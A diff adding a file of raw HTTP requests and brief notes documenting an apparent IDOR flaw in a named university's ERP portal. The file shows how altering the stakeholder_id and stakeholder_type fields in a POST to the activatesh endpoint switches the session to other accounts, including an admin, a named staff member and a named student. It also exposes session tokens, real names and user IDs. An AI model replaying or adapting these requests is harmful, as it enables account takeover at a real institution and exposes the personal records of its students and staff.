@@ -1,0 +1,194 @@
+
+POST /erp/secure/fw/activatesh HTTP/1.1
+Host: smile.nitw.ac.in
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004; erpToken=SMILE%23ERP%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 38
+Origin: https://smile.nitw.ac.in
+Referer: https://smile.nitw.ac.in/erp/secure/fw/selectsh
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
+stakeholder_type=S&stakeholder_id=7712
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+//IDOR Vulnerability is found on the smile.ntiw.ac.in
+stakeholder_id = referencial imperssion of the person
+stakeholder_type = there are three types which are employee(E) min(A)student (S) Ad
+employee main person is govindarao D stakeholder code is 208 and the id is 1 and is the sole owner of everything on the main site
+
+//When IDOR request is being sent it is reflecting any other id that is there in the site  
+
+GET /erp/secure/fw/home HTTP/1.1
+Host: smile.nitw.ac.in
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004; erpToken=SMILE%23ERP%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; loggedInSHName=Admin%20User%201%20-%20NITW%20%5BA0001%5D
+Upgrade-Insecure-Requests: 1
+
+
+GET /erp/secure/fw/home HTTP/1.1
+Host: smile.nitw.ac.in
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004; erpToken=SMILE%23ERP%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; loggedInSHName=Govinda%20Rao%20D%20%5B208%5D; bc=
+Upgrade-Insecure-Requests: 1
+Priority: u=0, i
+
+GET /erp/secure/fw/home HTTP/1.1
+Host: smile.nitw.ac.in
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004; erpToken=SMILE%23ERP%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; loggedInSHName=Govinda%20Rao%20D%20%5B208%5D; bc=
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: cross-site
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
+
+//the request which i got from the smile site step by step 
+POST /erp/login HTTP/1.1
+Host: smile.nitw.ac.in
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 38
+Origin: https://smile.nitw.ac.in
+Referer: https://smile.nitw.ac.in/erp/login?logout
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
+username=&password=
+
+
+
+GET /erp/secure/fw/home HTTP/1.1
+Host: smile.nitw.ac.in
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
+GET /erp/login HTTP/1.1
+Host: smile.nitw.ac.in
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://smile.nitw.ac.in/erp/secure/fw/selectsh
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
+POST /erp/secure/fw/activatesh HTTP/1.1
+Host: smile.nitw.ac.in
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004; erpToken=SMILE%23ERP%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 38
+Origin: https://smile.nitw.ac.in
+Referer: https://smile.nitw.ac.in/erp/secure/fw/selectsh
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
+stakeholder_type=S&stakeholder_id=7712
+
+GET /erp/secure/fw/home HTTP/1.1
+Host: smile.nitw.ac.in
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004; erpToken=SMILE%23ERP%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; loggedInSHName=Neelam%20Jashwanth%20%5B24CSB0A49%5D
+Upgrade-Insecure-Requests: 1
+Priority: u=0, i
+
+GET /erp/secure/fw/home HTTP/1.1
+Host: smile.nitw.ac.in
+Cookie: _ga_JLPV6L6XLH=GS2.1.s1764930461$o1$g1$t1764930535$j60$l0$h0; _ga=GA1.1.1358130280.1764930462; smileToken=SMILE%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; instituteName=NATIONAL%20INSTITUTE%20OF%20TECHNOLOGY%20WARANGAL; instituteWebDomain=nitw.ac.in; instituteShortName=NITW; instituteAddr=Warangal%2C%20Telangana%20506004; erpToken=SMILE%23ERP%23KJYVCOKYK9OH6GNM9HLSII0DVZXPCZCGDKM2T7BTH8MZMM4745AD3F97B7F862F63DA5833CB06FA376732A43B8FD8C431C60679564BF746C3DYEEPPRMYKLFYUT0XRD4JQDPXH8DCV4P1Y3BU8V8KJOFKZEM4; loggedInSHName=Neelam%20Jashwanth%20%5B24CSB0A49%5D
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:150.0) Gecko/20100101 Firefox/150.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: cross-site
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
